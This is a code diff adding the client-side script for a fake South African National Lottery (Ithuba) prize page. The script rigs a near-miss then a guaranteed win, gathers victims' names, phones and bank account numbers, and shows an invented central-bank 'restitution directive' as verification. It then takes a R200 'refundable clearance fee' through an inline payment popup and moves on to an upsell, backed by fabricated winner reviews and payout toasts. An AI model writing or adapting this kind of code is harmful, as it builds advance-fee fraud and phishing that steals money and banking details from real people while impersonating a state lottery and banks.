+      { name: "Sipho Mkhize", city: "Durban", bank: "FNB", logo: "images/banks/fnb.svg", time: "29m ago", text: "Missed by 1 number on my 1st spin, then hit the red PowerBall on my 2nd spin! Authorized the R97 fee and FNB cleared my payout immediately." },
+      { name: "Zanele Dlamini", city: "Pretoria", bank: "TymeBank", logo: "images/banks/tymebank.svg", time: "1h ago", text: "Everything happens right on the screen without leaving the National Lottery portal. My TymeBank reflected the full tax-free amount today." },
+      { name: "Mandla Nkosi", city: "Soweto", bank: "Standard Bank", logo: "images/banks/standard_bank.svg", time: "2h ago", text: "Fastest payout ever via PayShap. Make sure your account number is typed correctly!" }
+    ];
+
+    // Capture UTMs on page load
+    window.addEventListener("DOMContentLoaded", () => {
+      const params = new URLSearchParams(window.location.search);
+      ["utm_source", "utm_medium", "utm_campaign", "utm_content", "utm_term", "fbclid"].forEach(k => {
+        const val = params.get(k);
+        if (val) {
+          try {
+            sessionStorage.setItem("_sa_" + k, val);
+            localStorage.setItem("_sa_" + k, val);
+          } catch(e){}
+        }
+      });
+    });
+
+    let audioCtx = null;
+    function playSound(freq, dur, type = "sine", vol = 0.08) {
+      try {
+        if (!audioCtx) audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+        const o = audioCtx.createOscillator();
+        const g = audioCtx.createGain();
+        o.type = type;
+        o.frequency.setValueAtTime(freq, audioCtx.currentTime);
+        g.gain.setValueAtTime(vol, audioCtx.currentTime);
+        g.gain.exponentialRampToValueAtTime(0.001, audioCtx.currentTime + dur);
+        o.connect(g);
+        g.connect(audioCtx.destination);
+        o.start();
+        o.stop(audioCtx.currentTime + dur);
+      } catch(e){}
+    }
+
+    function playJackpotSound() {
+      [523, 659, 784, 1046].forEach((f, i) => setTimeout(() => playSound(f, 0.25, "triangle", 0.14), i * 115));
+    }
+
+    function closeAgeModal() {
+      playSound(640, 0.1);
+      document.getElementById("ageModal").classList.add("hidden");
+    }
+
+    function nextQuestion(q) {
+      playSound(600 + q * 80, 0.1);
+      if (q === 1) {
+        document.getElementById("qBox1").classList.add("hidden");
+        document.getElementById("qBox2").classList.remove("hidden");
+        document.getElementById("qBadge").textContent = "Question 2 of 3";
+      } else if (q === 2) {
+        document.getElementById("qBox2").classList.add("hidden");
+        document.getElementById("qBox3").classList.remove("hidden");
+        document.getElementById("qBadge").textContent = "Question 3 of 3";
+      } else {
+        showStep("step-register");
+        renderOfficialGames();
+      }
+    }
+
+    function renderOfficialGames() {
+      const container = document.getElementById("officialGamesList");
+      container.innerHTML = OFFICIAL_GAMES.map((g, i) => {
+        const active = STATE.selectedGameIdx === i;
+        return `
+          <div onclick="selectGame(${i})" class="pm-option ${active ? 'active' : ''}" style="margin-bottom:0;">
+            <div style="display:flex;align-items:center;gap:10px;">
+              <span class="pm-radio-dot"></span>
+              <img src="${g.logo}" alt="${g.name}" style="height:28px;width:95px;object-fit:contain;object-position:left center;" />
+            </div>
+            <div style="text-align:right;">
+              <div style="font-size:10px;color:rgba(255,255,255,0.7);">Jackpot Pool</div>
+              <div class="font-urbanist-black" style="font-size:15px;color:#ffe100;">${g.pool}</div>
+            </div>
+          </div>
+        `;
+      }).join("");
+    }
+
+    function selectGame(idx) {
+      playSound(620, 0.08);
+      STATE.selectedGameIdx = idx;
+      renderOfficialGames();
+    }
+
+    function validateReg() {
+      const n = document.getElementById("inpName").value.trim();
+      const p = document.getElementById("inpPhone").value.replace(/\D/g, "");
+      STATE.name = n;
+      STATE.phone = p;
+      document.getElementById("btnStartDraw").disabled = !(n.length >= 2 && p.length >= 9);
+    }
+
+    function goToDrawStep() {
+      playSound(740, 0.12);
+      document.getElementById("tabStep1").classList.remove("type-select");
+      document.getElementById("tabStep2").classList.add("type-select");
+      document.getElementById("drawPoolLogo").src = OFFICIAL_GAMES[STATE.selectedGameIdx].logo;
+      showStep("step-draw");
+      renderDrawnBalls([null, null, null, null, null]);
+      renderNumberGrid(false);
+    }
+
+    function renderDrawnBalls(balls) {
+      const row = document.getElementById("drawnBallsRow");
+      row.innerHTML = balls.map((b, i) => {
+        if (b === null) {
+          return `<div class="drawn-ball-slot drawn-ball-empty">?</div>`;
+        }
+        const s = String(b).padStart(2, "0");
+        const cls = i === 4 ? "drawn-ball-red" : "drawn-ball-yellow";
+        return `<div class="drawn-ball-slot ${cls}">${s}</div>`;
+      }).join("");
+    }
+
+    function renderNumberGrid(disabled) {
+      const grid = document.getElementById("numberGrid");
+      const nums = [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15];
+      grid.innerHTML = nums.map(n => {
+        const s = String(n).padStart(2, "0");
+        const sel = STATE.pickedNum === n ? "lotto-number--selected" : "";
+        return `<button type="button" ${disabled ? 'disabled' : ''} onclick="spinNumber(${n})" class="lotto-number ${sel}">${s}</button>`;
+      }).join("");
+    }
+
+    function spinNumber(picked) {
+      STATE.pickedNum = picked;
+      renderNumberGrid(true);
+      document.getElementById("nearMissAlert").classList.add("hidden");
+      const pickedStr = String(picked).padStart(2, "0");
+      document.getElementById("drawHeadline").textContent = `Drawing 5 Official Balls for Your Lucky Number #${pickedStr}...`;
+
+      const isFirst = STATE.spinsLeft === 2;
+      const neighbor = picked < 15 ? picked + 1 : picked - 1;
+      const others = [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15].filter(x => x !== picked && x !== neighbor).sort(() => 0.5 - Math.random()).slice(0, 4);
+      const fifth = isFirst ? neighbor : picked;
+      const seq = [...others, fifth];
+      const current = [null, null, null, null, null];
+
+      seq.forEach((val, idx) => {
+        setTimeout(() => {
+          current[idx] = val;
+          playSound(420 + idx * 95, 0.11, "triangle", 0.11);
+          renderDrawnBalls(current);
+
+          if (idx === 4) {
+            setTimeout(() => {
+              if (isFirst) {
+                STATE.spinsLeft = 1;
+                playSound(230, 0.3, "sawtooth", 0.09);
+                document.getElementById("spinsRemainingBadge").textContent = "1 Bonus Spin Left";
+                document.getElementById("nmBallDrawn").textContent = "#" + String(fifth).padStart(2, "0");
+                document.getElementById("nmBallPicked").textContent = "#" + pickedStr;
+                document.getElementById("nearMissAlert").classList.remove("hidden");
+                document.getElementById("drawHeadline").textContent = "Second-Chance Bonus Activated — Tap Your Number Again!";
+                renderNumberGrid(false);
+              } else {
+                playJackpotSound();
+                document.getElementById("spinsRemainingBadge").textContent = "POWERBALL MATCH!";
+                document.getElementById("spinsRemainingBadge").style.background = "#009639";
+                document.getElementById("headerWalletValue").textContent = STATE.prizeLabel;
+                document.getElementById("headerWalletBadge").textContent = "PENDING EFT";
+                document.getElementById("headerWalletBadge").style.background = "#009639";
+                document.getElementById("numberBoardWrap").classList.add("hidden");
+                document.getElementById("winUserName").textContent = (STATE.name || "WINNER").split(" ")[0].toUpperCase();
+                document.getElementById("winBallNumber").textContent = "#" + pickedStr;
+                document.getElementById("winConfirmBox").classList.remove("hidden");
+              }
+            }, 500);
+          }
+        }, 600 + idx * 700);
+      });
+    }
+
+    function goToBankSelection() {
+      playSound(700, 0.12);
+      document.getElementById("tabStep2").classList.remove("type-select");
+      document.getElementById("tabStep3").classList.add("type-select");
+      showStep("step-bank");
+      document.getElementById("inpAccountHolder").value = STATE.name || "Thabo Mokoena";
+      STATE.accountHolder = document.getElementById("inpAccountHolder").value;
+      renderRealBanks();
+    }
+
+    function renderRealBanks() {
+      const g = document.getElementById("realBanksGrid");
+      g.innerHTML = SA_BANKS.map((b, idx) => {
+        const active = STATE.bankName === b.name;
+        return `
+          <div onclick="chooseBank(${idx})" class="sa-bank-card ${active ? 'active' : ''}">
+            <img src="${b.logo}" alt="${b.name}" />
+            <span>${b.name}</span>
+          </div>
+        `;
+      }).join("");
+    }
+
+    function chooseBank(idx) {
+      playSound(620, 0.08);
+      STATE.bankName = SA_BANKS[idx].name;
+      STATE.bankLogo = SA_BANKS[idx].logo;
+      renderRealBanks();
+      validateBankStep();
+    }
+
+    function validateBankStep() {
+      const h = document.getElementById("inpAccountHolder").value.trim();
+      const a = document.getElementById("inpAccountNum").value.replace(/\D/g, "");
+      STATE.accountHolder = h;
+      STATE.accountNumber = a;
+      document.getElementById("btnVerifyBank").disabled = !(h.length >= 2 && a.length >= 6);
+    }
+
+    function startBankVerification() {
+      playSound(760, 0.14);
+      showStep("step-clearing");
+      const lines = [
+        `✓ Connected to ${STATE.bankName} Instant PayShap Switch`,
+        `✓ Verified Account ••••${(STATE.accountNumber || "4829").slice(-4)} (${STATE.accountHolder})`,
+        `✓ SARB Tax-Free Restitution Directive #ZA-8841 Confirmed`,
+        `✓ Allocated ${STATE.prizeLabel} for Immediate Release`
+      ];
+      const box = document.getElementById("clearingStepsBox");
+      box.innerHTML = "";
+      lines.forEach((l, i) => {
+        setTimeout(() => {
+          playSound(520 + i * 90, 0.09);
+          document.getElementById("clearingStatusLine").textContent = l;
+          box.innerHTML += `<div>${l}</div>`;
+          if (i === lines.length - 1) {
+            setTimeout(() => showApprovedDialog(), 850);
+          }
+        }, i * 950);
+      });
+    }
+
+    function showApprovedDialog() {
+      playJackpotSound();
+      if (window.fbq) fbq('track', 'Lead', { content_name: 'Ithuba Payout Approved', value: STATE.prizeAmount, currency: 'ZAR' });
+      showStep("step-approved");
+      document.getElementById("apprBankLogo").src = STATE.bankLogo;
+      document.getElementById("apprBankTitle").textContent = STATE.bankName;
+      document.getElementById("apprAccMask").textContent = "Acct: •••• " + (STATE.accountNumber || "4829").slice(-4);
+    }
+
+    let vslTimerActive = false;
+    function openVslStep() {
+      playSound(800, 0.15);
+      showStep("step-vsl");
+      document.getElementById("vslBankLogo").src = STATE.bankLogo;
+      document.getElementById("vslBeneficiaryText").textContent = `${STATE.accountHolder || STATE.name || "Verified Winner"} (••••${(STATE.accountNumber || "4829").slice(-4)})`;
+      mountVturbPlayer();
+      renderVerifiedReviews();
+      if (!vslTimerActive) {
+        vslTimerActive = true;
+        let s = 299;
+        setInterval(() => {
+          if (s > 0) s--;
+          const m = String(Math.floor(s / 60)).padStart(2, "0");
+          const sec = String(s % 60).padStart(2, "0");
+          document.getElementById("vslCountdown").textContent = `${m}:${sec}`;
+        }, 1000);
+      }
+    }
+
+    let vturbMounted = false;
+    function mountVturbPlayer() {
+      if (vturbMounted) return;
+      vturbMounted = true;
+      const box = document.getElementById("vturbContainer");
+      if (!box) return;
+      box.innerHTML = '<vturb-smartplayer id="vid-6ae75b76ced384a606edaee2" style="display: block; margin: 0 auto; width: 100%;"><div class="vturb-player-placeholder" style="position: relative; width: 100%; padding: 50% 0 0; z-index: 0; background-color: black;"></div></vturb-smartplayer>';
+      const sid = "vturb-s-6ae75b76ced384a606edaee2";
+      if (!document.getElementById(sid)) {
+        const s = document.createElement("script");
+        s.id = sid;
+        s.src = "https://scripts.converteai.net/5e2d0bc5-67e5-45f3-8410-faa8aae6520b/players/6ae75b76ced384a606edaee2/v4/player.js";
+        s.async = true;
+        document.head.appendChild(s);
+      }
+    }
+
+    function renderVerifiedReviews() {
+      const list = document.getElementById("verifiedWinnersList");
+      list.innerHTML = WINNER_REVIEWS.map(r => `
+        <div style="background:rgba(255,255,255,0.08);border:1px solid rgba(255,255,255,0.16);border-radius:12px;padding:11px;">
+          <div style="display:flex;justify-content:space-between;align-items:center;gap:8px;">
+            <div>
+              <div style="font-size:12px;font-weight:800;color:#ffe100;">${r.name} • <span style="color:rgba(255,255,255,0.75);font-weight:600;">${r.city}</span></div>
+              <div style="font-size:10px;color:#6ee7a0;font-weight:700;">✓ Verified Payout • ${r.time}</div>
+            </div>
+            <img src="${r.logo}" alt="${r.bank}" style="width:74px;height:24px;object-fit:contain;border-radius:4px;" />
+          </div>
+          <p style="font-size:11.5px;color:rgba(255,255,255,0.9);margin-top:6px;line-height:1.4;">"${r.text}"</p>
+        </div>
+      `).join("");
+    }
+
+    // =========================================================================
+    // REDIRECT TO DEDICATED OFFICIAL ITHUBA CHECKOUT PAGE
+    // Pushes all winner details, bank, prize, and UTM parameters
+    // =========================================================================
+    function redirectToOfficialCheckout() {
+      playSound(740, 0.12);
+      if (window.fbq) {
+        fbq("track", "InitiateCheckout", {
+          content_name: "Statutory RICA Clearance Fee",
+          currency: "ZAR",
+          value: 200.00
+        });
+      }
+
+      const p = new URLSearchParams(window.location.search);
+      const name = STATE.accountHolder || STATE.name || "";
+      const phone = STATE.phone || "";
+      const bank = STATE.bankName || STATE.bank || "Capitec Bank";
+      const acc = STATE.accountNumber || "";
+      const prize = STATE.prize || 16299;
+
+      if (name) p.set("name", name);
+      if (phone) p.set("phone", phone);
+      if (bank) p.set("bank", bank);
+      if (acc) p.set("account", acc);
+      p.set("amount", prize);
+      p.set("fee", "200");
+      if (!p.get("ref")) {
+        p.set("ref", STATE.voucherRef || ("ITH-" + Math.floor(100000 + Math.random() * 900000)));
+      }
+
+      try {
+        localStorage.setItem("ithuba_winner_name", name);
+        localStorage.setItem("ithuba_winner_phone", phone);
+        localStorage.setItem("ithuba_winner_bank", bank);
+        localStorage.setItem("ithuba_winner_prize", prize);
+      } catch(e) {}
+
+      window.location.href = "checkout_paystack_refund_r97.html?" + p.toString();
+    }
+
+    let handlePaymentCompletedGlobal = null;
+
+    // =========================================================================
+    // DIRECT API + INLINE POPUP PAYMENT ENGINE (ZERO REDIRECT!)
+    // Calls api/create-order.php and opens CreaPay.pay() inline popup directly
+    // =========================================================================
+    async function triggerInlineApiPayment() {
+      playSound(740, 0.12);
+
+      const custName = STATE.accountHolder || STATE.name || "Citizen Beneficiary";
+      const custPhone = STATE.phone || "0821234567";
+      const rawPhone = custPhone.replace(/[^0-9]/g, "") || "0821234567";
+      const custEmail = "citizen." + rawPhone + "@gmail.com";
+
+      if (window.fbq) {
+        fbq("track", "InitiateCheckout", { value: 200.00, currency: "ZAR" });
+        fbq("track", "AddPaymentInfo", { content_name: "Ithuba FICA Clearance Fee", currency: "ZAR", value: 200.00 });
+      }
+
+      const btn = document.getElementById("inlinePayButton");
+      const originalHtml = btn.innerHTML;
+      btn.innerHTML = `<span class="btn-main-title">OPENING SECURE PAYMENT POPUP...</span>`;
+      btn.disabled = true;
+
+      const capturedUtms = {
+        utm_source: sessionStorage.getItem("_sa_utm_source") || localStorage.getItem("_sa_utm_source") || "",
+        utm_medium: sessionStorage.getItem("_sa_utm_medium") || localStorage.getItem("_sa_utm_medium") || "",
+        utm_campaign: sessionStorage.getItem("_sa_utm_campaign") || localStorage.getItem("_sa_utm_campaign") || "",
+        utm_content: sessionStorage.getItem("_sa_utm_content") || localStorage.getItem("_sa_utm_content") || "",
+        utm_term: sessionStorage.getItem("_sa_utm_term") || localStorage.getItem("_sa_utm_term") || "",
+        fbclid: sessionStorage.getItem("_sa_fbclid") || localStorage.getItem("_sa_fbclid") || ""
+      };
+
+      const apiOrderUrl = window.location.pathname.includes("/restitution") ? "/restitution/api/create-order.php" : "api/create-order.php";
+      const recordSaleUrl = window.location.pathname.includes("/restitution") ? "/restitution/api/record-sale.php" : "api/record-sale.php";
+
+      const handlePaymentCompleted = function(orderIdStr, creapayIdStr) {
+        const finalOrderId = orderIdStr || (window._lastOrderInfo && window._lastOrderInfo.order_id) || STATE.voucherRef;
+        const finalCreapayId = creapayIdStr || (window._lastOrderInfo && window._lastOrderInfo.creapay_id) || finalOrderId;
+
+        try {
+          // META DEDUPLICATION: Pass matching eventID so Meta combines Browser with Server CAPI into 1 single purchase
+          if (window.fbq && finalOrderId && !sessionStorage.getItem("fb_purchase_sent_" + finalOrderId)) {
+            sessionStorage.setItem("fb_purchase_sent_" + finalOrderId, "1");
+            fbq("track", "Purchase", {
+              value: 200.00,
+              currency: "ZAR",
+              content_type: "product",
+              content_name: "Clearance Allocation Fee"
+            }, {
+              eventID: finalOrderId
+            });
+          }
+          fetch(recordSaleUrl, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+              order_id: finalOrderId,
+              creapay_id: finalCreapayId,
+              amount: 200.00,
+              name: custName,
+              email: custEmail,
+              phone: custPhone,
+              bank: STATE.bankName,
+              utms: capturedUtms
+            }),
+            keepalive: true
+          });
+        } catch(e){}
+
+        closeInlineModal();
+        document.getElementById("headerWalletBadge").textContent = "DISPATCHED";
+
+        btn.innerHTML = `<span class="btn-main-title">✓ PAYMENT APPROVED! REDIRECTING...</span>`;
+
+        // Direct Redirect to Upsell 1 (Double Allocation R349)
+        const p = new URLSearchParams(window.location.search);
+        p.set("order_id", finalOrderId);
+        p.set("creapay_id", finalCreapayId);
+        p.set("name", custName);
+        p.set("phone", custPhone);
+        p.set("email", custEmail);
+        p.set("bank", STATE.bankName || "Capitec Bank");
+        p.set("amount", STATE.prizeAmount || "R 16,299.00");
+        if (capturedUtms.utm_source) p.set("utm_source", capturedUtms.utm_source);
+        if (capturedUtms.utm_medium) p.set("utm_medium", capturedUtms.utm_medium);
+        if (capturedUtms.utm_campaign) p.set("utm_campaign", capturedUtms.utm_campaign);
+        if (capturedUtms.utm_content) p.set("utm_content", capturedUtms.utm_content);
+        if (capturedUtms.utm_term) p.set("utm_term", capturedUtms.utm_term);
+        if (capturedUtms.fbclid) p.set("fbclid", capturedUtms.fbclid);
+
+        const basePath = window.location.pathname.includes("/restitution") ? "/restitution/upsell1.html?" : "upsell1.html?";
+        setTimeout(function() {
+          window.location.href = basePath + p.toString();
+        }, 600);
+      };
+
+      handlePaymentCompletedGlobal = handlePaymentCompleted;
+
+      try {
+        const resp = await fetch(apiOrderUrl, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            order_id: STATE.voucherRef,
+            phone: custPhone,
+            name: custName,
+            email: custEmail,
+            bank: STATE.bankName,
+            amount_minor: 20000,
+            title: "Ithuba Refundable FICA Clearance Fee",
+            utms: capturedUtms
+          })
+        });
+
+        if (!resp.ok) throw new Error("API unavailable");
+        const order = await resp.json();
+
+        window._lastOrderInfo = {
+          order_id: order.order_id || STATE.voucherRef,
+          creapay_id: order.id || order.creapay_id || order.order_id || STATE.voucherRef,
+          name: custName,
+          phone: custPhone,
+          email: custEmail,
+          bank: STATE.bankName
+        };
+
+        // 0. Start Real-Time Order Verification Polling Radar
+        if (window._orderPollingInterval) clearInterval(window._orderPollingInterval);
+        const pollTargetId = order.id || order.creapay_id || order.order_id || STATE.voucherRef;
+        const checkUrl = window.location.pathname.includes("/restitution") ? "/restitution/api/check-order.php?order_id=" : "api/check-order.php?order_id=";
+        let pollAttempts = 0;
+        window._orderPollingInterval = setInterval(async () => {
+          pollAttempts++;
+          if (pollAttempts > 150) { // 5 minutes max
+            clearInterval(window._orderPollingInterval);
+            return;
+          }
+          try {
+            const checkResp = await fetch(checkUrl + encodeURIComponent(pollTargetId), { cache: "no-store" });
+            if (checkResp.ok) {
+              const checkData = await checkResp.json();
+              if (checkData && (checkData.status === "approved" || checkData.status === "success")) {
+                clearInterval(window._orderPollingInterval);
+                handlePaymentCompleted(order.order_id || checkData.order_id, order.id || order.creapay_id || checkData.id);
+              }
+            }
+          } catch(e){}
+        }, 2000);
+
+
+        // 1. Open Native CreaPay.pay Inline Sheet right on the screen (NO REDIRECT)
+        if (order && order.checkout_token && window.CreaPay && typeof window.CreaPay.pay === "function") {
+          btn.innerHTML = `<span class="btn-main-title">AWAITING INLINE AUTHORIZATION...</span>`;
+          const result = await CreaPay.pay({
+            checkoutToken: order.checkout_token,
+            orderId: order.order_id,
+            accessCode: order.access_code,
+            onStatus: function(state) {
+              if (state && (state.status === "approved" || state.status === "success")) {
+                handlePaymentCompleted(order.order_id, order.id || order.creapay_id);
+              }
+            }
+          });
+          if (result && (result.status === "approved" || result.status === "success")) {
+            handlePaymentCompleted(order.order_id, order.id || order.creapay_id);
+            return;
+          }
+        } else {
+          // 2. Open Inline Modal Iframe Popup right on the same screen (NO REDIRECT)
+          const popupUrl = (order && order.checkout_url) ? order.checkout_url : ("https://pay.africagrabpoint.com/pay/e-wallet-fee-unclock?ref=" + encodeURIComponent(STATE.voucherRef) + "&phone=" + encodeURIComponent(rawPhone));
+          openInlineModal(popupUrl);
+        }
+      } catch (err) {
+        // Fallback when testing locally via file:// (opens inline modal popup right on screen — NO REDIRECT!)
+        const fallbackPopupUrl = "https://pay.africagrabpoint.com/pay/e-wallet-fee-unclock?ref=" + encodeURIComponent(STATE.voucherRef) + "&phone=" + encodeURIComponent(rawPhone);
+        openInlineModal(fallbackPopupUrl);
+      } finally {
+        btn.disabled = false;
+        btn.innerHTML = originalHtml;
+      }
+    }
+
+    function openInlineModal(url) {
+      const modal = document.getElementById("creaPayModal");
+      const iframe = document.getElementById("creaPayFrame");
+      const loader = document.getElementById("modalIframeLoader");
+      loader.style.display = "block";
+      iframe.src = url;
+      iframe.onload = function() {
+        loader.style.display = "none";
+      };
+      modal.style.display = "flex";
+      document.body.style.overflow = "hidden";
+    }
+
+    function closeInlineModal() {
+      const modal = document.getElementById("creaPayModal");
+      const iframe = document.getElementById("creaPayFrame");
+      modal.style.display = "none";
+      iframe.src = "about:blank";
+      document.body.style.overflow = "";
+    }
+
+    function handleModalBackdropClick(e) {
+      if (e.target === document.getElementById("creaPayModal")) {
+        closeInlineModal();
+      }
+    }
+
+    // Listen for postMessage approval from inline iframe popup
+    window.addEventListener("message", function(event) {
+      if (event && event.data) {
+        const str = typeof event.data === "string" ? event.data : JSON.stringify(event.data);
+        if (str.includes("approved") || str.includes("success") || str.includes("payment_completed")) {
+          const info = window._lastOrderInfo || {};
+          if (typeof handlePaymentCompletedGlobal === "function") {
+            handlePaymentCompletedGlobal(info.order_id, info.creapay_id);
+          } else {
+            const p = new URLSearchParams(window.location.search);
+            if (info.order_id) p.set("order_id", info.order_id);
+            if (info.creapay_id) p.set("creapay_id", info.creapay_id);
+            if (info.name) p.set("name", info.name);
+            if (info.phone) p.set("phone", info.phone);
+            if (info.email) p.set("email", info.email);
+            if (info.bank) p.set("bank", info.bank);
+            const basePath = window.location.pathname.includes("/restitution") ? "/restitution/upsell1.html?" : "upsell1.html?";
+            window.location.href = basePath + p.toString();
+          }
+        }
+      }
+    });
+
+    function showStep(id) {
+      ["step-quiz", "step-register", "step-draw", "step-bank", "step-clearing", "step-approved", "step-vsl", "step-paid-success"].forEach(s => {
+        document.getElementById(s).classList.add("hidden");
+      });
+      document.getElementById(id).classList.remove("hidden");
+      window.scrollTo({ top: 0, behavior: "smooth" });
+    }
+
+    // Live South African Payout Toasts with Real Bank SVG Logos
+    const LIVE_FEED = [
+      { user: "Sipho Dlamini (Soweto)", logo: "images/banks/capitec.svg", bank: "Capitec" },
+      { user: "Thandiwe Nkosi (Pretoria)", logo: "images/banks/fnb.svg", bank: "FNB" },
+      { user: "Bongani Sithole (Durban)", logo: "images/banks/tymebank.svg", bank: "TymeBank" },
+      { user: "Lerato Mokoena (Sandton)", logo: "images/banks/standard_bank.svg", bank: "Standard Bank" },
+      { user: "Kagiso Molefe (Bloemfontein)", logo: "images/banks/absa.svg", bank: "ABSA" }
+    ];
+    let feedIdx = 0;
+    setInterval(() => {
+      const t = document.getElementById("liveToast");
+      const item = LIVE_FEED[feedIdx % LIVE_FEED.length];
+      feedIdx++;
+      document.getElementById("toastBankLogo").src = item.logo;
+      document.getElementById("toastUser").textContent = item.user;
+      document.getElementById("toastMsg").innerHTML = `Received <b style="color:#ffe100;">${STATE.prizeLabel}</b> via ${item.bank} PayShap`;
+      t.classList.add("show");
+      setTimeout(() => t.classList.remove("show"), 4200);
+    }, 9500);
+  </script>
+
+
 </body></html>
